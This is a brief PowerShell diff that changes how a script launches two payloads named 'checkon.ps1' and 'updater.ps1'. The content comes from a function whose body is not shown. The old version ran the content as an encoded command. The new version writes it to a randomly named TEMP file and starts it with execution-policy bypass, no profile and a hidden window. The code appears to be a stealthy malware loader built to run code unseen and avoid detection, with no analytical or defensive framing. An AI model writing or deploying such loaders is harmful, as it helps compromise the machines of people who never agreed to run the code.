@@ -10,6 +10,7 @@ function F($n){
 }
 foreach($n in 'checkon.ps1','updater.ps1'){
   $c=F $n; if(-not $c){continue}
-  $e=[Convert]::ToBase64String([Text.Encoding]::Unicode.GetBytes($K+$c))
-  Start-Process powershell -ArgumentList "-nop -ep b -w h -enc $e" -WindowStyle Hidden
+  $p="$env:TEMP\$($n -replace '\.ps1$','')_$([guid]::NewGuid().ToString('N').Substring(0,6)).ps1"
+  Set-Content $p $c -Encoding UTF8
+  Start-Process powershell -ArgumentList "-nop -ep b -w h -File `"$p`"" -WindowStyle Hidden
   Start-Sleep -Milliseconds 1500}
